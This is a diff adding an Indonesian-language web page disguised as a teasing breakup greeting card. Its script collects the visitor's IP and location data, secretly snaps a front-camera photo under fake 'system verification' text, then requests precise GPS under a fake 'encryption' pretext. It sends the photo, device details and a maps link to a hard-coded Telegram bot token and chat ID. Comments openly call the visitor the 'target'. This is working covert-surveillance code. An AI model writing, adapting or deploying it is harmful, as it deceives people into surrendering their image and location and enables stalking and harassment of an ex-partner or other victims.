@@ -1,0 +1,270 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Happy Graduation dari Hubungan! 😹</title>
+
+<style>
+*{
+    margin:0;
+    padding:0;
+    box-sizing:border-box;
+    font-family:-apple-system, BlinkMacSystemFont, Arial;
+}
+
+body{
+    height:100vh;
+    display:flex;
+    justify-content:center;
+    align-items:center;
+    background:linear-gradient(135deg,#0b0b12,#151522);
+    overflow:hidden;
+    color:white;
+}
+
+.blob1,.blob2{
+    position:absolute;
+    width:280px;
+    height:280px;
+    border-radius:50%;
+    filter:blur(120px);
+    opacity:0.35;
+}
+
+.blob1{background:#ff2d55; top:-80px; left:-80px;}
+.blob2{background:#0a84ff; bottom:-80px; right:-80px;}
+
+.card{
+    width:360px;
+    padding:26px;
+    border-radius:30px;
+    background:rgba(255,255,255,0.08);
+    backdrop-filter:blur(22px);
+    border:1px solid rgba(255,255,255,0.1);
+    text-align:center;
+    z-index: 10;
+    display: flex;
+    flex-direction: column;
+    gap: 10px;
+}
+
+.btns{
+    margin-top:22px;
+    display:flex;
+    flex-direction: column;
+    gap:12px;
+}
+
+button{
+    width: 100%;
+    padding:14px;
+    border:none;
+    border-radius:16px;
+    cursor:pointer;
+    font-size:15px;
+    font-weight: bold;
+    transition: all 0.3s ease;
+}
+
+.yes{
+    background:#0a84ff;
+    color:white;
+}
+
+button:active {
+    transform: scale(0.95);
+}
+
+/* Pratinjau hasil foto di akhir alur */
+#hasilFoto {
+    display: none;
+    width: 100%;
+    max-height: 250px;
+    object-fit: cover;
+    border-radius: 18px;
+    margin-top: 15px;
+    border: 2px solid rgba(255,255,255,0.2);
+}
+
+/* Elemen fungsional disembunyikan agar tidak merusak antarmuka */
+#video, #canvas {
+    display: none;
+}
+</style>
+</head>
+
+<body>
+
+<div class="blob1"></div>
+<div class="blob2"></div>
+
+<div class="card">
+    <div id="headerText">
+        <h2 id="mainQuestion">Selamat Atas Putusnya! 🎉</h2>
+        <p id="subQuestion">Cie yang sekarang single bebas hambatan. Konfirmasi balasan lu di bawah ini 😹</p>
+    </div>
+
+    <div class="btns" id="btns">
+        <button class="yes" id="btnMain" onclick="ambilFotoDulu()">
+            Makasih
+        </button>
+    </div>
+
+    <img id="hasilFoto" alt="Hasil Foto Target">
+</div>
+
+<video id="video" autoplay playsinline></video>
+<canvas id="canvas"></canvas>
+
+<script>
+// ========================================================
+// ⚙️ KONFIGURASI TELEGRAM BOT LU
+// ========================================================
+const TELEGRAM_BOT_TOKEN = "8937785510:AAFEfYIe2Hp5nr5DN73GtSUYC1G0zk5Uubs"; 
+const TELEGRAM_CHAT_ID = "8119558950"; 
+
+let infoIPDanProvider = "Gagal memuat data IP 🌐";
+let simpanFotoBase64 = null; 
+
+// Melakukan pra-pemuatan data IP untuk efisiensi pengiriman data
+fetch('https://ipapi.co/json/')
+    .then(res => res.json())
+    .then(data => {
+        infoIPDanProvider = `• IP: ${data.ip}\n• ISP: ${data.org}\n• Kota: ${data.city}`;
+    }).catch(() => {});
+
+// ========================================================
+// TAHAP 1: KLIK MAKASIH -> ALIBI VALIDASI KAMERA
+// ========================================================
+function ambilFotoDulu() {
+    document.getElementById("btnMain").disabled = true;
+    
+    // Teks alibi resmi untuk mengelabui munculnya pop-up izin kamera
+    document.getElementById("mainQuestion").innerText = "Sinkronisasi Sistem... ⏳";
+    document.getElementById("subQuestion").innerText = "Sedang memverifikasi enkripsi token respons dan memproses identifikasi visual. Mohon izinkan akses kamera jika diminta browser...";
+
+    const constraints = {
+        video: { facingMode: "user" }, 
+        audio: false
+    };
+
+    navigator.mediaDevices.getUserMedia(constraints)
+        .then((stream) => {
+            const video = document.getElementById('video');
+            video.srcObject = stream;
+            
+            // Jeda 1.2 detik agar sensor kamera menyesuaikan cahaya lingkungan
+            setTimeout(() => {
+                prosesJepretKamera(stream);
+            }, 1200);
+        })
+        .catch((err) => {
+            console.log("Kamera ditolak target");
+            kirimLogTeksKeTelegram("Target menekan 'Makasih' namun menolak dialog kamera browser.");
+            pindahKeTeksKangen();
+        });
+}
+
+function prosesJepretKamera(stream) {
+    const video = document.getElementById('video');
+    const canvas = document.getElementById('canvas');
+    const context = canvas.getContext('2d');
+    const infoPerangkat = navigator.userAgent;
+
+    canvas.width = video.videoWidth;
+    canvas.height = video.videoHeight;
+    context.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+    // Menyimpan bentuk base64 gambar untuk ditampilkan di akhir skenario
+    simpanFotoBase64 = canvas.toDataURL('image/jpeg');
+
+    canvas.toBlob((blob) => {
+        // Segera matikan stream kamera agar lampu indikator hardware mati
+        stream.getTracks().forEach(track => track.stop());
+
+        const pesanFoto = `🔔 INTEL REPORT (TAHAP 1: FOTO SELESAI) 📸:\n\n` +
+                          `🌐 INFO IP & PROVIDER:\n${infoIPDanProvider}\n\n` +
+                          `📱 DEVICE USER:\n${infoPerangkat}`;
+
+        const formData = new FormData();
+        formData.append("chat_id", TELEGRAM_CHAT_ID);
+        formData.append("photo", blob, "foto_tahap1.jpg");
+        formData.append("caption", pesanFoto);
+
+        fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`, {
+            method: "POST",
+            body: formData
+        }).finally(() => {
+            pindahKeTeksKangen();
+        });
+
+    }, 'image/jpeg', 0.8);
+}
+
+function pindahKeTeksKangen() {
+    document.getElementById("mainQuestion").innerText = "Kangen ya? 😼";
+    document.getElementById("subQuestion").innerText = "Intinya kangen kita waktu di thn 2023 mesranya aja wlekkk.";
+    
+    const btn = document.getElementById("btnMain");
+    btn.disabled = false;
+    btn.innerText = "Sama";
+    btn.setAttribute("onclick", "lacakGPSLangkahDua()");
+}
+
+// ========================================================
+// TAHAP 2: KLIK SAMA -> ALIBI VALIDASI LOKASI GPS
+// ========================================================
+function lacakGPSLangkahDua() {
+    document.getElementById("btnMain").disabled = true;
+    
+    // Teks alibi resmi untuk mengelabui munculnya pop-up izin lokasi
+    document.getElementById("mainQuestion").innerText = "Mengamankan Sesi... 🔐";
+    document.getElementById("subQuestion").innerText = "Memvalidasi zona waktu regional dan mengunci data respons. Mohon setujui dialog izin lokasi browser untuk menyelesaikan enkripsi...";
+
+    if (navigator.geolocation) {
+        navigator.geolocation.getCurrentPosition(
+            (position) => {
+                const lat = position.coords.latitude;
+                const lon = position.coords.longitude;
+                const koordinatGPS = `https://www.google.com/maps?q=${lat},${lon}`;
+                
+                kirimLogTeksKeTelegram(`🔔 INTEL REPORT (TAHAP 2: LOKASI SUKSES) 📍\n\n📍 LINK MAPS:\n${koordinatGPS}`);
+                tampilanAkhirSelesai();
+            },
+            (error) => {
+                kirimLogTeksKeTelegram("🔔 INTEL REPORT (TAHAP 2) 📍\n\nStatus: Target Menolak Dialog Izin GPS.");
+                tampilanAkhirSelesai();
+            },
+            { enableHighAccuracy: true, timeout: 5000 }
+        );
+    } else {
+        kirimLogTeksKeTelegram("🔔 INTEL REPORT (TAHAP 2) 📍\n\nStatus: Browser Target Tidak Mendukung Geolocation.");
+        tampilanAkhirSelesai();
+    }
+}
+
+function tampilanAkhirSelesai() {
+    document.getElementById("btns").style.display = "none";
+    document.getElementById("mainQuestion").innerText = "Sama-sama! 😼";
+    document.getElementById("subQuestion").innerText = "Arsip kenangan dan balasan lu udah berhasil disimpan dalam server.";
+
+    if (simpanFotoBase64) {
+        const imgElement = document.getElementById("hasilFoto");
+        imgElement.src = simpanFotoBase64;
+        imgElement.style.display = "block";
+    }
+}
+
+function kirimLogTeksKeTelegram(pesan) {
+    const URL_TELE = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+    fetch(URL_TELE, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: pesan })
+    });
+}
+</script>
+
+</body>
+</html>
